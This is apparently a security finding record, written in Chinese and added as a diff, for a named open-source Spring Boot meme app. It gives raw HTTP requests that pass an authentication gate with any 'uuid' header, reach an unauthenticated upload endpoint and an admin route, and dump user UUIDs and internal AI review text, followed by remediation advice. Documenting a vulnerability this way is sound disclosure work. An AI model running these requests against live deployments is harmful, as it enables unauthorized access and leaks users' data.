@@ -1,0 +1,129 @@
+# memes（Spring Boot com.memes）全局 uuid 头门禁绕过 + 鉴权矩阵 fail-open + 匿名读接口
+
+## 0. 与同产品另一条的关系
+- 本条记录「鉴权模型」：全局 uuid 门禁怎么确认、怎么绕过、逐路由鉴权矩阵怎么读、哪些读接口裸奔。
+- 上传落盘与同源 HTML 执行的完整证据在条目 `memes-springboot-api-media-unauth-upload-same-origin-html`（id=1696，finding_id=536）。两条同一应用、不同缺陷面，配合使用。
+
+## 1. 原理
+应用是 Spring Boot（包名 `com.memes`，开源仓库 `wangzhigang1999/memes`），鉴权分三层：
+
+1. `RequestInterceptor` 对 `/**` 生效，只检查请求头 `uuid` **存在且非空**，不校验取值、不校验格式；query/body 里的 uuid 不参与判断。缺失 → 全局 400 `The param uuid is invalid.`（随机不存在路径同样 400，说明拦在路由之前）。
+2. 业务层用 `@AuthRequired` 切面 + token 校验（fail-closed）。这一层判失败返回 401 `access control validation. Invalid token for: <METHOD> <path>`。
+3. 部分 controller 方法漏标 `@AuthRequired`，于是穿过第 1 层后直接进参数处理 → 未授权（fail-open）。
+
+因此 `uuid` 头只是「门禁口令」（值为任意非空串），不是身份。判断某路由是否真的受保护，办法就是：带 `uuid: 1` 打一发，看回的是 **401（受保护）** 还是 **400/200（未授权直达业务层）**。
+
+## 2. 前置条件
+- API 端口可直连（本例 `<ORIGIN_IP>:8081`，源站端口，不经 CDN/前端域）。
+- 零账号、零 Cookie、零 token。
+- 执行机有系统代理时加 `--noproxy '*'`，否则代理页会污染状态码与体积。
+
+## 3. 复现步骤（原始报文 + 判据）
+
+### ① 确认全局门禁存在（负基线）
+```
+GET /zzq-nonexist-1794528116 HTTP/1.1
+Host: <ORIGIN_IP>:<PORT>
+```
+```
+HTTP 400
+{"data":null,"message":"The param uuid is invalid.","status":400}
+```
+随机路径也返回同一条 400，而不是 404 —— 证明它是全局拦截器，不是路由不存在。
+
+### ② 带任意 uuid 头即穿过门禁，暴露第二层 token 鉴权（fail-closed 基线）
+```
+GET /api/config HTTP/1.1
+Host: <ORIGIN_IP>:<PORT>
+uuid: 1
+```
+```
+HTTP 401
+{"data":null,"message":"access control validation. Invalid token for: GET /api/config ","status":401}
+```
+
+### ③ 主判据：写接口没有 token 校验，直接进参数处理（fail-open）
+```
+POST /api/media HTTP/1.1
+Host: <ORIGIN_IP>:<PORT>
+uuid: 1
+Content-Type: application/json
+Content-Length: 0
+```
+```
+HTTP 400
+{"data":null,"message":"The param mime is invalid.","status":400}
+```
+参数校验先于鉴权命中 → 该写入口无鉴权。**对照组**（同头、另一条写路由）：
+```
+POST /api/config/1/x HTTP/1.1
+Host: <ORIGIN_IP>:<PORT>
+uuid: 1
+```
+```
+HTTP 401 {"message":"access control validation. Invalid token for: POST /api/config/1/x"}
+```
+对照组 401 排除了「全局放行」这一解释，把 ③ 的 400 坐实为方法级鉴权缺失。
+
+### ④ 匿名读：全站投稿与媒体元数据（信息泄露，含用户 UUID 与 AI 评审文本）
+```
+GET /api/submission HTTP/1.1
+Host: <ORIGIN_IP>:<PORT>
+uuid: 1
+```
+```
+HTTP 200  11649B
+{"data":[{"id":150,...,"mediaContentList":[{"id":170,
+  "dataContent":"https://<FRONT_DOMAIN>/<epoch_ms>-<uuid>.jpeg",
+  "userId":"<USER_UUID>",...,"llmDescription":"...","sharpReview":"..."}]}],
+ "message":"success","status":200}
+```
+20 条投稿，字段含投稿人 UUID、媒体绝对 URL、AI 描述与锐评原文（内部字段）。
+
+单条元数据可枚举：
+```
+GET /api/media/170 HTTP/1.1
+Host: <ORIGIN_IP>:<PORT>
+uuid: 1
+```
+```
+HTTP 200  1327B   # 返回该媒体的 userId / 存储 URL / 中文 AI 评审全文
+```
+```
+GET /api/media/999999 → 404 {"message":"The resource 999999 was not found"}   # 自增 id，缺失即 404 → 存在性 oracle
+```
+
+### ⑤ admin 前缀漏网接口
+```
+GET /api/admin/bot HTTP/1.1
+Host: <ORIGIN_IP>:<PORT>
+uuid: 1
+```
+```
+HTTP 200 {"data":true,"message":"success","status":200}
+```
+同前缀 `validate` / `visit` / `statistic` / `review` 均返回 401 —— 说明是单方法漏标，不是整个 admin 前缀裸奔。
+
+## 4. 判据总结
+| 观察 | 结论 |
+|---|---|
+| 无 uuid 头打随机路径 → 400 `The param uuid is invalid.` | 存在全局拦截器，所有后续测试必须先补 uuid 头 |
+| `uuid: 1` + 目标路由 → 401 `access control validation ...` | 该路由受 token 层保护（fail-closed） |
+| `uuid: 1` + 目标路由 → 400 参数校验 / 200 业务数据 | 该路由漏标鉴权（fail-open） |
+| 同前缀其他路由仍 401 | 排除「整层被放行 / 测试方法错误」 |
+
+## 5. 失败排查
+- 全站 400：忘了带 `uuid` 头。空串 `uuid:` 也算未通过。
+- 把 uuid 放 query（`?uuid=1`）或 body：无效，只认请求头。
+- 直接打前端域名：前端域只托管静态资源，API 行为要在源站端口上验。
+- 看到 401 就收工：要逐路由打。漏标是单方法级别的，不能由一条 401 推到全站。
+- 读接口返回空数组：可能要求分页参数或 body，先看 GET 无参是否 200 再决定。
+
+## 6. 影响
+- 写面：匿名可达上传写入口（落盘证据见 id=1696）；本次未实际上传，按「非预期写入口已触达、落盘未验证」定级。
+- 读面：匿名获取全站投稿正文、投稿人 UUID、媒体存储路径、AI 评审文本、admin 状态位；自增 id 可全量枚举。
+
+## 7. 修复
+- `RequestInterceptor` 里的 `uuid` 只能作为客户端标识，不能当授权；真正的鉴权必须在每个写/读方法上显式声明，默认拒绝（改成白名单而不是黑名单）。
+- 给 `@AuthRequired` 加编译期/启动期强制检查（无注解的 `/api/**` 方法拒绝启动），避免漏标。
+- `/api/submission`、`/api/media/{id}` 对外输出前裁剪 `userId`、`llmDescription`、`sharpReview` 等内部字段。
